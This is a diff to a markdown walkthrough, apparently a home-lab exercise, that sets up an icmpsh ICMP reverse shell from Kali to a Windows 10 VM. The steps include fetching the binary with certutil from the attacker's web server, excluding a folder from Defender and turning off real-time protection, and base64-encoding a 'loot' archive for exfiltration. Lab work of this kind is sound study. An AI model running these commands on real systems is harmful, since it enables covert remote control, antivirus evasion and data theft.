@@ -498,17 +498,76 @@ git clone https://github.com/bdamele/icmpsh.git
 ```
 cd icmpsh
 ```
+* Output Screenshot:
+<img width="716" height="368" alt="image" src="https://github.com/user-attachments/assets/81a93ba7-4732-43f6-bd42-e38eb2752f91" />
 
 * Host the folder with Python's built-in web server so the Windows VM can pull the binary:
 ```
 python3 -m http.server 80
 ```
 
+2. Create a working folder and exclude it (run this in an elevated PowerShell)
+```
+mkdir C:\lab
+```
+
+```
+Add-MpPreference -ExclusionPath "C:\lab"
+```
+* Output Screenshot:
+<img width="756" height="381" alt="image" src="https://github.com/user-attachments/assets/04ddc258-989d-4bed-a759-8231a9ae90de" />
+
+
+3. **Ensure Real-Time Protections is off in Windows Security**
 * On the Windows 10 VM, open a non-admin command prompt and download the slave with `certutil`.
+
 * Command:
 
 ```
 certutil -urlcache -split -f http://10.0.17.25/icmpsh.exe icmpsh.exe
 ```
 
-2. Ensure Real-Time Protections is off in Windows Security
+* Output Screenshot:
+<img width="869" height="188" alt="image" src="https://github.com/user-attachments/assets/87417af5-ed95-47c1-90b7-33327bcae4f5" />
+
+4. Move `icmpsh.exe` to my new C:\lab folder:
+```
+mv C:\temp\icmpsh.exe C:\lab\
+```
+
+* Output:
+<img width="705" height="282" alt="image" src="https://github.com/user-attachments/assets/6df12f43-2bd7-4e08-8143-24482338079b" />
+
+5. Prepare the Kali master (server)
+* The master needs `Python impacket`. On current Kali it is already present; if not, install it:
+```
+sudo apt install -y python3-impacket
+```
+
+6. **Critical**, stop the Linux kernel from answering the pings itself, or the slave will send data but never receive my commands
+* Command:
+```
+sudo sysctl -w net.ipv4.icmp_echo_ignore_all=1
+```
+
+7. Start the master. The syntax is the source IP (my Kali IP) followed by the destination IP (my Windows VM IP):
+* Command:
+```
+sudo python3 icmpsh_m.py 10.0.17.25 10.0.17.50
+```
+
+8. Back on Windows Launch the slave:
+* In the `C:\lab` path in command prompt type:
+```
+icmpsh.exe -t 10.0.17.25
+```
+
+9. Exfiltrate the archive (base64 bridge)
+* `icmpsh` gives a shell, not a file copier. Turn the binary archive into safe text on Windows, bring the text across, and rebuild it on Kali. In the `icmpsh` shell (which is running on Windows), encode the archive:
+* Command:
+```
+certutil -encode C:\lab\loot.7z C:\lab\loot.b64
+```
+```
+type C:\lab\loot.b64
+```
